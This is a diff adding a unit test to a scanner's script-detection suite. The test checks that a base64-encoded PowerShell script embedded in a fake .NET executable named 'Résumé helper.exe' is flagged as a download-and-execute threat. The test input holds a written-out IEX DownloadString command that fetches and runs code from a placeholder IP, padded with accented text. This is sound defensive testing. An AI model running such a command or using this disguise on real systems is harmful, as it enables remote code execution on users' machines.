@@ -136,6 +136,17 @@ public class ScriptDetectionTests
         Assert.Equal(AssessmentDecision.Block, analysis.Assessment.Decision);
     }
 
+    [Fact]
+    public void Inspect_DotNetProgramHostingAccentedPowerShell_IsJudgedByEmbeddedScript()
+    {
+        var script = "# Résumé àéèêëîïôöùûüç àéèêëîïôöùûüç àéèêëîïôöùûüç àéèêëîïôöùûüç àéèêëîïôöùûüç\r\nIEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')";
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+
+        var analysis = InspectBytes("Résumé helper.exe", CreateDotNetPe("System.Management.Automation", encoded));
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
     private static FileAnalysis InspectText(string name, string content) => InspectBytes(name, Encoding.UTF8.GetBytes(content));
 
     private static FileAnalysis InspectBytes(string name, byte[] content, string? declaredFileName = null)
